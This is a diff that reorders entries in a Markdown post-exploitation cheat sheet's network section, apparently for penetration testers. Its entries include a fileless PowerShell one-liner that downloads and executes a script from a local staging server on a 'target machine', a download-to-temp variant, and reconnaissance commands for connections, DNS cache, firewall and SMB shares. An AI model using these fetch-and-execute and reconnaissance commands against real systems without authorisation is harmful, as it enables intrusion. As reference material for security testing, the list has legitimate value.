@@ -58,13 +58,33 @@
 
 ### :octocat: NetWork
 
+⭕ List established connections 🔑 **Privileges:** UserLand
+
+    cmd /c netstat -ano|findstr "ESTABLISHED"
+
+⭕ Start webserver in current directory 🔑 **Privileges:** UserLand
+
+    python -m http.server --bind 192.168.1.72 8080
+
+⭕ Download cmdlet to target machine and exec (FileLess) 🔑 **Privileges:** UserLand
+ 
+    iex(iwr("http://192.168.1.72/webserver.ps1"))
+
+⭕ Download cmdlet to target machine 🔑 **Privileges:** UserLand
+
+    iwr -Uri http://192.168.1.72/webserver.ps1 -OutFile $env:tmp\webserver.ps1
+
 ⭕ Fetch HTML headers 🔑 **Privileges:** UserLand
 
     cmd /c curl --head "https://example.com"
 
-⭕ List established connections 🔑 **Privileges:** UserLand
+⭕ List contents of a remote directory 🔑 **Privileges:** UserLand
 
-    cmd /c netstat -ano|findstr "ESTABLISHED"
+    cmd /c curl --list-only "https://example.com/foo/"
+
+⭕ List Host DNS Entrys 🔑 **Privileges:** UserLand
+
+    cmd /c ipconfig /displaydns | findstr /C:"Record Name" /C:"A (Host) Record"
 
 ⭕ List firewall rules 🔑 **Privileges:** UserLand
 
@@ -73,14 +93,6 @@
 ⭕ List firewall rules 🔑 **Privileges:** UserLand
 
     cmd /c netsh advfirewall show currentprofile
-
-⭕ Start webserver in current directory 🔑 **Privileges:** UserLand
-
-    python -m http.server --bind 192.168.1.72 8080
-
-⭕ List contents of a remote directory 🔑 **Privileges:** UserLand
-
-    cmd /c curl --list-only "https://example.com/foo/"
 
 ⭕ List SMB shares 🔑 **Privileges:** UserLand
 
@@ -93,18 +105,6 @@
 ⭕ Start remote firewall 🔑 **Privileges:** Administrator
 
     cmd /c netsh advfirewall set allprofiles state on
-
-⭕ List Host DNS Entrys 🔑 **Privileges:** UserLand
-
-    cmd /c ipconfig /displaydns | findstr /C:"Record Name" /C:"A (Host) Record"
-
-⭕ Download cmdlet to target machine and exec (FileLess) 🔑 **Privileges:** UserLand
- 
-    iex(iwr("http://192.168.1.72/webserver.ps1"))
-
-⭕ Download cmdlet to target machine 🔑 **Privileges:** UserLand
-
-    iwr -Uri http://192.168.1.72/webserver.ps1 -OutFile $env:tmp\webserver.ps1
 
 ⭕ Get User Agent 🔑 **Privileges:** UserLand
 
